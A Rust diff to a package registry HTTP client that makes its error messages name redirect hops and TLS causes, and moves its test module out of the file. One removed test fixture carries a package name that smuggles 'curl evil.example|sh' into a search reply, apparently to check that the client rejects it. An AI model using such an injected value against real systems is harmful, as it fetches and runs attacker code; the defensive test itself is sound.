@@ -4,7 +4,7 @@ use http::StatusCode;
 use serde::de::DeserializeOwned;
 use specforge_effects::http::{Any, MAX_REDIRECTS};
 use specforge_effects::{
-    Header, HttpOutcome, HttpRequest, OutcomeClass, Redirected, SharedHttp, Unreachable,
+    Cause, Header, HttpOutcome, HttpRequest, OutcomeClass, Redirected, SharedHttp, Unreachable,
 };
 use specforge_registry_wire::reply::{self, Failure};
 use specforge_registry_wire::{
@@ -78,7 +78,7 @@ impl HttpRegistryClient {
         subject: &str,
     ) -> Result<T, RegistryError> {
         let outcome = self.send(&self.call("GET", address, credential, MAX_PACKAGE_BYTES));
-        answer(outcome, named, subject)
+        answer(outcome, address, named, subject)
     }
 }
 
@@ -136,9 +136,11 @@ impl RegistryClient for HttpRegistryClient {
             credential.filter(|c| c.is_for(registry) && registry.url.same_origin(wasm_url));
         let outcome = self.send(&self.call("GET", wasm_url, credential, metadata.download_limit()));
         match outcome.status {
-            Some(200) | None => read(outcome).map(|(_, body)| body).map_err(|why| {
-                unread(why, wasm_url, &subject_of(metadata), || over_text(metadata))
-            }),
+            Some(200) | None => read(outcome, wasm_url)
+                .map(|(_, body)| body)
+                .map_err(|why| {
+                    unread(why, wasm_url, &subject_of(metadata), || over_text(metadata))
+                }),
             Some(_) => Err(failure_of(outcome, wasm_url, wasm_url)),
         }
     }
@@ -202,7 +204,7 @@ impl RegistryClient for HttpRegistryClient {
                 version: version.to_string(),
             });
         }
-        answer(outcome, &named, &format!("{name}@{version}"))
+        answer(outcome, &url, &named, &format!("{name}@{version}"))
     }
 
     fn authenticate(
@@ -219,38 +221,77 @@ impl RegistryClient for HttpRegistryClient {
             .headers
             .push(Header::plain("Content-Type", "application/json"));
         request.body = Some(b"{}".to_vec());
-        let body: TokenVerified = answer(self.send(&request), &named, registry.url.written())?;
+        let body: TokenVerified =
+            answer(self.send(&request), &url, &named, registry.url.written())?;
         Ok(body.expires_at)
     }
 }
 
-/// Why a call's answer was not read to its end.
-enum Unread {
+/// Why a call's answer was not read to its end, and the hop it reached when a redirect led it away from the address
+/// it was sent to.
+struct Unread {
+    why: Why,
+    /// The address that failed when it is not the one called (the transport's `final_url`: a redirect's target, the
+    /// server's text, masked and escaped with the rest of the message through the door).
+    hop: Option<String>,
+}
+
+/// What stopped a call.
+enum Why {
     /// Longer than its limit: its `Content-Length` said so, or its `limit + 1`th byte arrived.
     Over,
     /// No answer, or a body still arriving, when the call's timeout ran out.
     Late,
     /// The transport failed while reading the body, for this reason.
-    Broken(Unreachable),
-    /// No answer came: the class of what stopped the call.
-    Unanswered(OutcomeClass),
+    Broken(Unreachable, Option<Cause>),
+    /// No answer came: the class of what stopped the call, and the finer cause the transport knew.
+    Unanswered(OutcomeClass, Option<Cause>),
 }
 
-/// An answer's status and whole body (ADR 0250: the port read at most the call's cap, all of it within its
-/// timeout), or why there is none. The transport's own text (`outcome.detail`) is not kept: it names the address as
-/// the `url` crate rewrote it, so an error names the address as written and the class alone ([`unanswered`]).
-fn read(outcome: HttpOutcome) -> Result<(u16, Vec<u8>), Unread> {
-    match (outcome.class, outcome.status) {
-        (OutcomeClass::Ok | OutcomeClass::Status(_), Some(status)) => Ok((status, outcome.body)),
-        (OutcomeClass::Capped, _) => Err(Unread::Over),
-        (OutcomeClass::Unreachable(Unreachable::Timeout), _) => Err(Unread::Late),
-        (OutcomeClass::Unreachable(why), Some(_)) => Err(Unread::Broken(why)),
-        (class, _) => Err(Unread::Unanswered(class)),
+impl Unread {
+    /// The answer was larger than its limit, at the address called.
+    fn over() -> Self {
+        Unread {
+            why: Why::Over,
+            hop: None,
+        }
     }
 }
 
-/// What stopped a call, in words: the class of its outcome.
-fn unanswered(class: OutcomeClass) -> String {
+/// An answer's status and whole body (ADR 0250: the port read at most the call's cap, all of it within its
+/// timeout), or why there is none, for the call sent to `sent`. The transport's own text (`outcome.detail`) is not
+/// kept: it names the address as the `url` crate rewrote it, so an error names the address as written, and says the
+/// class and the cause in words ([`unanswered`]), and the hop that failed when a redirect led elsewhere.
+fn read(outcome: HttpOutcome, sent: &str) -> Result<(u16, Vec<u8>), Unread> {
+    let hop = (outcome.final_url != sent).then(|| outcome.final_url.clone());
+    let why = match (outcome.class, outcome.status) {
+        (OutcomeClass::Ok | OutcomeClass::Status(_), Some(status)) => {
+            return Ok((status, outcome.body));
+        }
+        (OutcomeClass::Capped, _) => Why::Over,
+        (OutcomeClass::Unreachable(Unreachable::Timeout), _) => Why::Late,
+        (OutcomeClass::Unreachable(why), Some(_)) => Why::Broken(why, outcome.cause),
+        (class, _) => Why::Unanswered(class, outcome.cause),
+    };
+    Err(Unread { why, hop })
+}
+
+/// What stopped a call, in words: the cause the transport knew when it is one a person must tell apart, else the
+/// class of its outcome.
+fn unanswered(class: OutcomeClass, cause: Option<Cause>) -> String {
+    match cause {
+        Some(Cause::UntrustedCertificate) => {
+            return "the server's certificate is not one this machine trusts".into();
+        }
+        Some(Cause::NotTls) => {
+            return "the server does not speak TLS, though the address is https://".into();
+        }
+        Some(Cause::NotHttp) => return "the server answered with something other than HTTP".into(),
+        Some(Cause::LocationNoUrl) => {
+            return "it was redirected to a Location that is no URL".into();
+        }
+        None => {}
+    }
     match class {
         OutcomeClass::Unreachable(why) => match why {
             Unreachable::Dns => "its host name did not resolve",
@@ -269,6 +310,8 @@ fn unanswered(class: OutcomeClass) -> String {
             "it was redirected from https to http".into()
         }
         OutcomeClass::Redirect(Redirected::Refused) => "a redirect was refused".into(),
+        OutcomeClass::Deadline => "it ran out of time".into(),
+        OutcomeClass::Denied => "the call was not permitted".into(),
         other => format!("the call ended as {other}"),
     }
 }
@@ -278,7 +321,7 @@ fn unanswered(class: OutcomeClass) -> String {
 #[cfg(any(test, feature = "testing"))]
 pub(crate) fn oversized(metadata: &PackageMetadata) -> RegistryError {
     unread(
-        Unread::Over,
+        Unread::over(),
         &metadata.wasm_url,
         &subject_of(metadata),
         || over_text(metadata),
@@ -300,44 +343,56 @@ fn over_text(metadata: &PackageMetadata) -> String {
     }
 }
 
-/// The error a body that was read as `why` is, for the answer at `address` about `subject`; `over` says what it
-/// exceeded.
+/// The error a body that was read as `unread` is, for the answer at `address` about `subject`; `over` says what it
+/// exceeded. When a redirect led the call to another hop, the error names that hop as where it failed (D-24(3)): the
+/// address called answered, with the redirect.
 fn unread(
-    why: Unread,
+    unread: Unread,
     address: &str,
     subject: &str,
     over: impl FnOnce() -> String,
 ) -> RegistryError {
-    match why {
-        Unread::Over => RegistryError::InvalidReply {
+    let at = |said: String| match &unread.hop {
+        Some(hop) => format!("it was redirected to {hop}, where {said}"),
+        None => said,
+    };
+    match unread.why {
+        Why::Over => RegistryError::InvalidReply {
             subject: subject.to_string(),
-            message: format!("{address}: {}", over()),
+            message: format!("{address}: {}", at(over())),
         },
-        Unread::Late => RegistryError::Timeout {
-            url: address.to_string(),
+        Why::Late => RegistryError::Timeout {
+            url: match &unread.hop {
+                Some(hop) => format!("{address}, redirected to {hop}"),
+                None => address.to_string(),
+            },
         },
-        Unread::Broken(why) => RegistryError::NetworkError {
+        Why::Broken(why, cause) => RegistryError::NetworkError {
             message: format!(
                 "failed to read the response body from {address}: {}",
-                unanswered(OutcomeClass::Unreachable(why))
+                at(unanswered(OutcomeClass::Unreachable(why), cause))
             ),
         },
-        Unread::Unanswered(class) => RegistryError::NetworkError {
-            message: format!("error sending request for {address}: {}", unanswered(class)),
+        Why::Unanswered(class, cause) => RegistryError::NetworkError {
+            message: format!(
+                "error sending request for {address}: {}",
+                at(unanswered(class, cause))
+            ),
         },
     }
 }
 
-/// `outcome`, the answer to the call sent to `address`, read the one way every call reads (ADR 0044 D2 as amended
+/// `outcome`, the answer to the call sent to `sent`, read the one way every call reads (ADR 0044 D2 as amended
 /// by ADR 0075). `address` is the call's address as an error names it: the registry's root as the user wrote it
 /// ([`specforge_registry_wire::RegistryRoot::written_address`]), never as the `url` crate rewrote it.
 fn answer<T: DeserializeOwned>(
     outcome: HttpOutcome,
+    sent: &str,
     address: &str,
     subject: &str,
 ) -> Result<T, RegistryError> {
     let retry_after = outcome.header("retry-after").map(str::to_string);
-    let (status, body) = read(outcome).map_err(|why| {
+    let (status, body) = read(outcome, sent).map_err(|why| {
         unread(why, address, subject, || {
             "the answer is larger than 64 MiB (67108864 bytes), more than any registry answer may be"
                 .into()
@@ -360,7 +415,10 @@ fn failure_of(outcome: HttpOutcome, address: &str, subject: &str) -> RegistryErr
     let status = outcome.status.unwrap_or_default();
     let retry_after = outcome.header("retry-after").map(str::to_string);
     // An over-long or broken failure body is read as none: the status alone decides.
-    let body = read(outcome).map(|(_, body)| body).unwrap_or_default();
+    let answered = outcome.final_url.clone();
+    let body = read(outcome, &answered)
+        .map(|(_, body)| body)
+        .unwrap_or_default();
     error_of(
         reply::failure(status, &body),
         retry_after.as_deref(),
@@ -446,352 +504,4 @@ fn parse_retry_after_ms(header: Option<&str>, now: SystemTime) -> u64 {
 }
 
 #[cfg(test)]
-mod tests {
-    use super::*;
-    use specforge_registry_wire::{ErrorBody, RegistryRoot};
-
-    const NOW: SystemTime = SystemTime::UNIX_EPOCH;
-
-    /// What a client makes of `status` and `body`, for a call to `http://r/v1/x`.
-    fn failed(status: u16, retry_after: Option<&str>, body: &str, subject: &str) -> RegistryError {
-        error_of(
-            reply::failure(status, body.as_bytes()),
-            retry_after,
-            "http://r/v1/x",
-            subject,
-            NOW,
-        )
-    }
-
-    /// `body` as the answer (200) to a call for `subject`, read the way every call reads one.
-    fn read<T: DeserializeOwned>(body: &[u8], subject: &str) -> Result<T, RegistryError> {
-        reply::read(200, body)
-            .map_err(|failure| error_of(failure, None, "http://r/x", subject, NOW))
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn a_search_reply_with_a_hit_that_is_no_package_name_is_r009() {
-        let body = br#"{"results":[{"name":"@sdk/greet; curl evil.example|sh","version":"9.9.9","description":""}]}"#;
-        let error = read::<SearchResults>(body, "greet").unwrap_err();
-        assert!(
-            matches!(error, RegistryError::InvalidReply { .. }),
-            "{error:?}"
-        );
-        let diagnostic = error.to_diagnostic();
-        assert_eq!(diagnostic.code, "R009");
-        assert!(
-            diagnostic.message.contains("is not a package name"),
-            "{diagnostic:?}"
-        );
-    }
-
-    fn error_body(message: &str) -> String {
-        serde_json::to_string(&ErrorBody::new(ErrorCode::NotFound, message)).unwrap()
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-110")]
-    fn every_call_reads_a_status_alike() {
-        let read = |status: u16, retry_after: Option<&str>, body: &str| {
-            failed(status, retry_after, body, "@acme/tool@1.0.0")
-        };
-        assert_eq!(
-            read(401, None, &error_body("token revoked")),
-            RegistryError::Unauthorized {
-                guidance: "token revoked".into()
-            }
-        );
-        assert_eq!(
-            read(401, None, ""),
-            RegistryError::Unauthorized {
-                guidance: "token expired or invalid".into()
-            }
-        );
-        assert_eq!(
-            read(403, None, &error_body("token lacks scope @acme")),
-            RegistryError::Forbidden {
-                guidance: "token lacks scope @acme".into()
-            }
-        );
-        assert_eq!(
-            read(404, None, &error_body("gone")),
-            RegistryError::NotFound {
-                specifier: "@acme/tool@1.0.0".into()
-            }
-        );
-        // A 404 is the registry's only with its NOT_FOUND error; a bare one says no registry serves the address.
-        let not_a_registry = RegistryError::InvalidReply {
-            subject: "@acme/tool@1.0.0".into(),
-            message: "http://r/v1/x: a 404 without the registry protocol's NOT_FOUND error: no registry serves this address".into(),
-        };
-        assert_eq!(read(404, None, ""), not_a_registry);
-        assert_eq!(read(404, None, "<html>not found</html>"), not_a_registry);
-        assert_eq!(
-            read(429, Some("60"), &error_body("slow down")),
-            RegistryError::RateLimited {
-                retry_after_ms: 60_000
-            }
-        );
-        assert_eq!(
-            read(429, None, ""),
-            RegistryError::RateLimited {
-                retry_after_ms: DEFAULT_RETRY_AFTER_MS
-            }
-        );
-        assert_eq!(
-            read(400, None, &error_body("bad form")),
-            RegistryError::Refused {
-                code: ErrorCode::NotFound,
-                message: "bad form".into()
-            }
-        );
-        assert_eq!(
-            read(500, None, &error_body("database is down")),
-            RegistryError::NetworkError {
-                message: "database is down".into()
-            }
-        );
-        assert_eq!(
-            read(502, None, ""),
-            RegistryError::NetworkError {
-                message: "registry answered 502 Bad Gateway".into()
-            }
-        );
-    }
-
-    /// A call that got no answer, or whose body broke off, names its address as given (the root as written) and the
-    /// class of what stopped it, never the transport's own text, which names the `url` crate's rewrite.
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn an_unanswered_call_names_its_address_as_written_and_its_class() {
-        let outcome = |class, status| HttpOutcome {
-            class,
-            status,
-            final_url: "http://127.0.0.1:1/x/v1/auth/verify".into(),
-            headers: Vec::new(),
-            body: Vec::new(),
-            detail: Some(
-                "error sending request for url (http://127.0.0.1:1/x/v1/auth/verify)".into(),
-            ),
-        };
-        let address = "HTTP://127.0.0.1:01/x/v1/auth/verify";
-        for (class, status, said) in [
-            (
-                OutcomeClass::Unreachable(Unreachable::Dns),
-                None,
-                "error sending request for HTTP://127.0.0.1:01/x/v1/auth/verify: its host name did not resolve",
-            ),
-            (
-                OutcomeClass::Redirect(Redirected::Downgrade),
-                None,
-                "error sending request for HTTP://127.0.0.1:01/x/v1/auth/verify: it was redirected from https to http",
-            ),
-            (
-                OutcomeClass::Deadline,
-                None,
-                "error sending request for HTTP://127.0.0.1:01/x/v1/auth/verify: the call ended as deadline",
-            ),
-            (
-                OutcomeClass::Unreachable(Unreachable::Reset),
-                Some(200),
-                "failed to read the response body from HTTP://127.0.0.1:01/x/v1/auth/verify: the connection was closed",
-            ),
-        ] {
-            let error = super::read(outcome(class, status))
-                .map(|_| ())
-                .map_err(|why| unread(why, address, "x", String::new))
-                .unwrap_err();
-            assert_eq!(
-                error,
-                RegistryError::NetworkError {
-                    message: said.into()
-                },
-                "{class}"
-            );
-        }
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-110")]
-    fn a_403_is_forbidden_whatever_the_call() {
-        // §3 R2: the same 403 was R005 for a version list and R002 for one version.
-        let body = error_body("token lacks scope @acme");
-        for subject in [
-            "@acme/tool",
-            "@acme/tool@1.0.0",
-            "http://r/v1/x/download",
-            "q",
-        ] {
-            let error = failed(403, None, &body, subject);
-            assert_eq!(
-                error,
-                RegistryError::Forbidden {
-                    guidance: "token lacks scope @acme".into()
-                }
-            );
-            let diagnostic = error.to_diagnostic();
-            assert_eq!(diagnostic.code, "R002");
-            assert!(diagnostic.message.contains("token lacks scope @acme"));
-        }
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn a_registry_refusal_is_its_own_error() {
-        let body = serde_json::to_string(&ErrorBody::new(
-            ErrorCode::UnsignedPackage,
-            "packages must be signed",
-        ))
-        .unwrap();
-        let error = failed(400, None, &body, "@acme/tool@1.0.0");
-        assert_eq!(
-            error,
-            RegistryError::Refused {
-                code: ErrorCode::UnsignedPackage,
-                message: "packages must be signed".into()
-            }
-        );
-        let diagnostic = error.to_diagnostic();
-        assert_eq!(diagnostic.code, "R008");
-        assert!(diagnostic.message.contains("UNSIGNED_PACKAGE"));
-        assert!(diagnostic.message.contains("packages must be signed"));
-        assert!(!diagnostic.suggestion.unwrap().contains("network"));
-
-        assert_eq!(
-            failed(400, None, "", "x"),
-            RegistryError::Refused {
-                code: ErrorCode::Unknown,
-                message: "registry answered 400 Bad Request".into()
-            }
-        );
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn a_reply_that_is_not_the_protocols_json_is_refused() {
-        let error = read::<PackageMetadata>(br#"{"name":"@a/b","version":"1.0.0"}"#, "@a/b@1.0.0")
-            .unwrap_err();
-        assert!(
-            matches!(&error, RegistryError::InvalidReply { subject, message }
-                if subject == "@a/b@1.0.0" && message.contains("sha256")),
-            "{error:?}"
-        );
-        assert_eq!(error.to_diagnostic().code, "R009");
-        assert!(matches!(
-            read::<VersionList>(b"<html>", "@a/b").unwrap_err(),
-            RegistryError::InvalidReply { .. }
-        ));
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn a_malformed_signature_in_a_reply_is_refused_with_r009() {
-        let body = br#"{"name":"@a/b","version":"1.0.0","sha256":"abababababababababababababababababababababababababababababababab","wasm_url":"/x","signature":{"sig":"x","public_key":"z","signed_at":"now"}}"#;
-        let error = read::<PackageMetadata>(body, "@a/b@1.0.0").unwrap_err();
-        assert!(
-            matches!(&error, RegistryError::InvalidReply { message, .. }
-                if message.contains("`sig` is not 128 hex")),
-            "{error:?}"
-        );
-        assert_eq!(error.to_diagnostic().code, "R009");
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-030")]
-    fn a_bare_404_is_r009_naming_the_address() {
-        let diagnostic = failed(404, None, "", "@acme/tool").to_diagnostic();
-
-        assert_eq!(diagnostic.code, "R009");
-        assert!(diagnostic.message.contains("http://r/v1/x"));
-        assert!(
-            diagnostic
-                .message
-                .contains("no registry serves this address")
-        );
-        let suggestion = diagnostic.suggestion.unwrap();
-        assert!(suggestion.contains("the registry's root"), "{suggestion}");
-        assert!(suggestion.contains("without /v1"), "{suggestion}");
-    }
-
-    #[test]
-    fn retry_after_delta_seconds() {
-        let now = SystemTime::UNIX_EPOCH + std::time::Duration::from_secs(1_000_000_000);
-        assert_eq!(parse_retry_after_ms(Some("120"), now), 120_000);
-        assert_eq!(parse_retry_after_ms(Some(" 30 "), now), 30_000);
-        assert_eq!(parse_retry_after_ms(Some("0"), now), 0);
-    }
-
-    #[test]
-    fn retry_after_http_date() {
-        let now = SystemTime::UNIX_EPOCH + std::time::Duration::from_secs(1_000_000_000);
-        let future = now + std::time::Duration::from_secs(90);
-        let past = now - std::time::Duration::from_secs(90);
-        assert_eq!(
-            parse_retry_after_ms(Some(&httpdate::fmt_http_date(future)), now),
-            90_000
-        );
-        assert_eq!(
-            parse_retry_after_ms(Some(&httpdate::fmt_http_date(past)), now),
-            0
-        );
-    }
-
-    #[test]
-    fn retry_after_absent_or_malformed_falls_back_to_default() {
-        let now = SystemTime::UNIX_EPOCH;
-        assert_eq!(parse_retry_after_ms(None, now), DEFAULT_RETRY_AFTER_MS);
-        assert_eq!(
-            parse_retry_after_ms(Some("soon"), now),
-            DEFAULT_RETRY_AFTER_MS
-        );
-    }
-
-    /// A listener that answers every request "no such package" and sends back the `Authorization` lines it saw.
-    fn catcher() -> (RegistryRoot, std::sync::mpsc::Receiver<String>) {
-        use std::io::{Read as _, Write as _};
-        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
-        let root = RegistryRoot::parse(&format!(
-            "http://127.0.0.1:{}/b",
-            listener.local_addr().unwrap().port()
-        ))
-        .unwrap();
-        let (seen, lines) = std::sync::mpsc::channel();
-        std::thread::spawn(move || {
-            for stream in listener.incoming() {
-                let Ok(mut stream) = stream else { continue };
-                let mut head = Vec::new();
-                let mut byte = [0u8; 1];
-                while !head.ends_with(b"\r\n\r\n") && stream.read(&mut byte).is_ok_and(|n| n == 1) {
-                    head.push(byte[0]);
-                }
-                let head = String::from_utf8_lossy(&head).to_ascii_lowercase();
-                let line = head.lines().find(|l| l.starts_with("authorization:"));
-                let _ = seen.send(line.unwrap_or("").to_string());
-                let body = r#"{"error":{"code":"NOT_FOUND","message":"gone"}}"#;
-                let _ = write!(
-                    stream,
-                    "HTTP/1.1 404 Not Found\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
-                    body.len()
-                );
-            }
-        });
-        (root, lines)
-    }
-
-    #[specforge_test_macros::test(requirement = "FEATURE-110")]
-    fn a_credential_goes_only_to_its_own_root() {
-        let (root, lines) = catcher();
-        let registry = RegistryConfig {
-            alias: "main".into(),
-            url: root.clone(),
-            scope_filter: None,
-            default_registry: true,
-        };
-        let name = PackageName::parse("@acme/thing").unwrap();
-        let other = RegistryRoot::parse("http://127.0.0.1:1/a").unwrap();
-        let client = HttpRegistryClient::new(std::sync::Arc::new(specforge_http::Client::new()));
-
-        let _ = client.versions(&name, &registry, Some(&RegistryCredential::new(other, "t")));
-        assert_eq!(
-            lines.recv().unwrap(),
-            "",
-            "a credential for another root was sent"
-        );
-
-        let _ = client.versions(&name, &registry, Some(&RegistryCredential::new(root, "t")));
-        assert_eq!(lines.recv().unwrap(), "authorization: bearer t");
-    }
-}
+mod tests;
